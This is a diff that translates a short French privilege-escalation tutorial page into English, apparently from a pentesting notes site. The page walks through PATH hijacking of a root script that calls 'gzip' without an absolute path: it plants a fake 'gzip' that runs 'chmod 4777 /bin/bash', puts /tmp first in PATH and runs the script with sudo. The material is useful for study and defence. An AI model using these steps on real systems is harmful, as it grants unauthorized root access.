@@ -2,29 +2,29 @@
 icon: route
 ---
 
-# Détournement du PATH (gzip) - Élévation de privilèges Linux
+# PATH Hijacking (gzip) - Linux Privilege Escalation
 
-### **Détournement du PATH (gzip)**
+### **Path diversion (gzip)**
 
-Nous listons les permissions sudo :
+We list the sudo permissions:
 
 ```bash
 sudo -l
 ```
 
-Nous trouvons un script exécutable en tant que root utilisant `gzip` sans chemin absolu.
+We find an executable script as root using `gzip` without absolute path.
 
 <figure><img src="../../.gitbook/assets/image (667).png" alt=""><figcaption></figcaption></figure>
 
-#### **Création d'un binaire malveillant**
+#### **Create a malicious binary**
 
-Nous créons un fichier `gzip` malveillant dans `/tmp/` :
+We create a malicious `gzip` file in `/tmp/`:
 
 ```bash
 chmod 4777 /bin/bash
 ```
 
-Nous modifions la variable `PATH` pour prioriser `/tmp/` :
+We modify the variable `PATH` to prioritise `/tmp/`:
 
 ```bash
 export PATH=/tmp/:$PATH
@@ -32,7 +32,7 @@ export PATH=/tmp/:$PATH
 
 <figure><img src="../../.gitbook/assets/image (668).png" alt=""><figcaption></figcaption></figure>
 
-Nous exécutons le script en tant que root :
+We run the script as root:
 
 ```bash
 sudo /opt/scripts/access_backup.sh
